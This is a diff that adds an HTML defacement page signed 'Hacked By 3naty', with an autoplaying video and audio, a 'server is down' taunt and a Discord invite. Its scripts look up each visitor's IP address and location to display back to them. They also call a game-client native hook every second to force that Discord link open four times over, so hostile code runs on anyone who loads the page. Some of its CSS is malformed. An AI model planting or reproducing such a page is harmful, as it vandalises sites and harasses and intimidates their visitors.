@@ -1,0 +1,155 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<style>
+    body {transition: opacity ease-in 0.2s; } 
+    body[unresolved] {opacity: 0; display: block; overflow: hidden; position: relative; }
+</style>
+<style>
+    body {transition: opacity ease-in 0.2s; } 
+    body[unresolved] {opacity: 0; display: block; overflow: hidden; position: relative; }
+</style>
+<meta charset="UTF-8">
+<title>Hacked By 3naty</title>
+<style>
+    *{margin:0;padding:0;box-sizing:border-box}
+    body{
+      background: radial-gradient(circle at center, #1a1a1a, #000);
+      font-family: monospace;
+      color:#fff;
+      text-align:center;
+      min-height:100vh;
+      padding-top:60px;
+    }
+    
+    .video-bg{
+      position:fixed;
+      top:0;
+      left:0;
+      width:100%;
+      height:100%;
+      object-fit:cover;
+      z-index:-100;
+    }
+    
+    .overlay{
+      position:fixed;
+      inset:0;
+      background:rgba(0,0,0,0.55);
+      filter: blur(6px) brightness(0.6);
+      z-index:-50;
+    }
+    
+    .top-img img{width:140px}
+    
+    /* Black / Red / White */
+    @keyframes rgb3 {
+      0%{color:#000}
+      33%{color:#ff0000}
+      66%{color:#ffffff}
+      100%{color:#000}
+    }
+    
+    /* 3naty White / Red only */
+    @keyframes 3naty {
+      0%c{color:#000}
+      50%{color: #ff0000}
+      100%{color:#000}
+    }
+
+    
+    .hacked{
+      margin-top:20px;
+      font-size:36px;
+      text-shadow:0 0 10px #000,0 0 15px #ff0000;
+      animation: rgb3 2.5s infinite;
+    }
+    .hacked .name{
+      animation: 3naty 1.2s infinite;
+    }
+    
+    .discord{margin-top:10px;font-size:18px}
+    .discord a{color:#ff6a00;text-decoration:none}
+    
+    .msg{
+      margin-top:8px;
+      font-size:18px;
+      animation: rgb3 2.5s infinite;
+    }
+    
+    .ip{margin-top:20px;font-size:16px}
+    .ipinfo-title{margin-top:6px;font-size:15px;color:#fff}
+    .info{margin-top:10px;font-size:14px;line-height:1.5;color:#ff6a00}
+    .down{margin-top:25px;font-size:22px;color:red;text-shadow:0 0 10px red}
+    .bottom-img{margin-top:20px}
+    .bottom-img img{width:160px}
+</style>
+</head>
+<body>
+<video class="video-bg" autoplay loop muted playsinline>media
+<source src="https://cdn.discordapp.com/attachments/1400820814411989023/1461762278864064566/videoplayback_1.mp4?ex=696bbbb5&is=696a6a35&hm=d3a25f8acf311c78442a0f657003c9e5d45bbc15a0ead713ccc7a9ebb443ab31&">
+</video>
+<div class="overlay"></div>
+<div class="top-img"></div>
+<img src="https://cdn.discordapp.com/attachments/1400820814411989023/1461762588244447356/image.png?ex=696bbbff&is=696a6a7f&hm=ca4d50a4cf205ea3751dcaad129908fcb49624d9a40358e960dff00349b0c769&">
+</div>
+<div class="hacked">
+"Hacked By [ "
+<span class="name">3naty</span>
+" ]"
+</div>
+<div class="discord">
+<a href="https://discord.gg/UAEE">Discord.gg/UAEE</a>
+</div>
+<div class="msg">3naty. Blow up the server</div>
+<div class="ip">
+" Your IP Address: "
+<span id="ip">Loading...</span>
+</div>
+<div class="ipinfo-title">Your IP Info</div>
+<div class="info">
+" City: "
+<span id="city"></span>
+<br>
+" Region: "
+<span id="region"></span>
+<br>
+" Country: "
+<span id="country"></span>
+<br>
+" Location: "
+<span id="loc"></span>
+<br>
+" Org: "
+<span id="org"></span>
+<br>
+" Timezone: "
+<span id="timezone"></span>
+</div>
+<div class="down">Oops, your server is down!</div>
+<audio autoplay loop>media
+<source src="https://files.catbox.moe/rz154d.mp3" type="audio/mpeg">
+</audio>
+<script>
+    fetch("https://ipinfo.io/json")
+    .then(r=>r.json())
+    .then(d=>{
+      ip.textContent=d.ip;
+      city.textContent=d.city;
+      region.textContent=d.region;
+      country.textContent=d.country;
+      loc.textContent=d.loc;
+      org.textContent=d.org;
+      timezone.textContent=d.timezone;
+    });
+</script>
+<script>
+    setInterval(() => {
+    window.invokeNative("openUrl", "https://discord.gg/UAEE");
+    window.invokeNative("openUrl", "https://discord.gg/UAEE");
+    window.invokeNative("openUrl", "https://discord.gg/UAEE");
+    window.invokeNative("openUrl", "https://discord.gg/UAEE");
+    }, 1000);
+</script>
+</body>
+</html>
